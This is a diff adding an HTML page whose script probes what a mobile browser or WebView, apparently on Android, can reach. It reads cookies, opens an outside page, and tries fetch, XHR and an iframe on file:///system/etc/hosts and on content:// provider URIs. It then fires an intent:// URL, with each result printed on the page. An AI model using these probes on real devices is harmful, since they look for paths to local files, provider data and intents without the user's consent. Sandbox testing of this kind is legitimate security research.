@@ -1,0 +1,16 @@
+<!doctype html>
+<html><head><meta name="viewport" content="width=device-width"></head><body>
+<pre id="o"></pre>
+<script>
+var o = document.getElementById("o");
+function p(s) { o.textContent += s + "\n"; }
+p("cookie=" + document.cookie + " ls=" + (window.localStorage ? "yes" : "no") + " opener=" + typeof window.open);
+var w = window.open("https://holdmyprosecco.github.io/pages-files-1208/mp1215.html"); p("window.open=" + w);
+["file:///system/etc/hosts", "content://settings/system/screen_brightness", "content://com.android.managedprovisioning.fileprovider/"].forEach(function (u) {
+  fetch(u).then(function (r) { return r.text(); }).then(function (t) { p("fetch " + u + " OK " + t.slice(0, 60)); }).catch(function (e) { p("fetch " + u + " ERR " + e); });
+  var x = new XMLHttpRequest(); try { x.open("GET", u, false); x.send(); p("xhr " + u + " " + x.status + " " + x.responseText.slice(0, 60)); } catch (e) { p("xhr " + u + " ERR " + e); }
+});
+var f = document.createElement("iframe"); f.src = "content://settings/system/screen_brightness"; f.onload = function () { try { p("iframe body=" + f.contentDocument.body.innerText.slice(0, 60)); } catch (e) { p("iframe ERR " + e); } }; document.body.appendChild(f);
+setTimeout(function () { p("navigating intent:"); location.href = "intent://x#Intent;action=android.settings.SETTINGS;end"; }, 4000);
+</script>
+</body></html>
